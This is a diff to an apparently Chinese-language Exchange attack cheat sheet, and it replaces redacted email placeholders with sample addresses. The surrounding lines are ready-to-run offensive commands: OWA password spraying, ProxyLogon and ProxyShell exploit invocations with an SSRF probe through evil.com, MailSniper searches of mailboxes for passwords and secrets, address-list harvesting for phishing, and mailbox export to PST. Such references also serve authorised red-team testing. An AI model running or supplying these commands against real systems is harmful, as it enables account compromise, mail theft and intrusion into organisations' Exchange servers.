@@ -48,7 +48,7 @@ spray -owa2 https://TARGET/owa -u users.txt -p 'P@ssword123'
 Invoke-PasswordSprayOWA -ExchHostname TARGET -UserList users.txt -Password 'Summer2024!'
 
 # 使用 ruler
-ruler -k --domain TARGET --username <EMAIL-REDACTED> --password 'Pass123' brute
+ruler -k --domain TARGET --username user@domain.com --password 'Pass123' brute
 
 # 使用 nxc (NetExec)
 nxc owa TARGET -u users.txt -p passwords.txt --module owa
@@ -90,7 +90,7 @@ nmap -p 443 --script http-vuln-cve2021-26855 TARGET
 
 ```bash
 # 使用 proxylogon exploit
-python3 proxylogon.py -t https://TARGET -e <EMAIL-REDACTED>
+python3 proxylogon.py -t https://TARGET -e admin@domain.com
 
 # 步骤：
 # 1. SSRF 获取后端管理员 SID
@@ -107,11 +107,11 @@ python3 proxylogon.py -t https://TARGET -e <EMAIL-REDACTED>
 
 ```bash
 # 检测 — 访问 autodiscover
-curl -sk "https://TARGET/autodiscover/autodiscover.json?@evil.com/owa/?&Email=autodiscover/<EMAIL-REDACTED>"
+curl -sk "https://TARGET/autodiscover/autodiscover.json?@evil.com/owa/?&Email=autodiscover/autodiscover.json%3F@evil.com"
 # 200 且返回 JSON → 存在 SSRF
 
 # 利用 — 通常使用现成 exploit
-python3 proxyshell_rce.py -u https://TARGET -e <EMAIL-REDACTED>
+python3 proxyshell_rce.py -u https://TARGET -e admin@domain.com
 
 # 步骤：
 # 1. /autodiscover SSRF → 获取 LegacyDN + SID
@@ -127,7 +127,7 @@ python3 proxyshell_rce.py -u https://TARGET -e <EMAIL-REDACTED>
 
 ```powershell
 # 使用 MailSniper 搜索关键词
-Invoke-SelfSearch -Mailbox <EMAIL-REDACTED> -ExchHostname TARGET \
+Invoke-SelfSearch -Mailbox user@domain.com -ExchHostname TARGET \
   -Terms "密码","password","VPN","key","secret","credentials"
 
 # 使用 EWS API 搜索
@@ -139,7 +139,7 @@ Invoke-SelfSearch -Mailbox <EMAIL-REDACTED> -ExchHostname TARGET \
 ```bash
 # 获取所有域用户邮箱（用于后续密码喷洒/钓鱼）
 # MailSniper
-Get-GlobalAddressList -ExchHostname TARGET -UserName <EMAIL-REDACTED> -Password 'Pass123'
+Get-GlobalAddressList -ExchHostname TARGET -UserName user@domain.com -Password 'Pass123'
 
 # 通过 OAB（Offline Address Book）
 curl -sk https://TARGET/oab/ --ntlm -u 'domain\user:Pass123'
@@ -151,7 +151,7 @@ curl -sk https://TARGET/oab/ --ntlm -u 'domain\user:Pass123'
 
 ```powershell
 # 导出指定用户邮箱（需要管理员权限）
-New-MailboxExportRequest -Mailbox <EMAIL-REDACTED> -FilePath \\exchange\c$\temp\admin.pst
+New-MailboxExportRequest -Mailbox admin@domain.com -FilePath \\exchange\c$\temp\admin.pst
 # 或通过 EWS 逐封下载
 ```
 
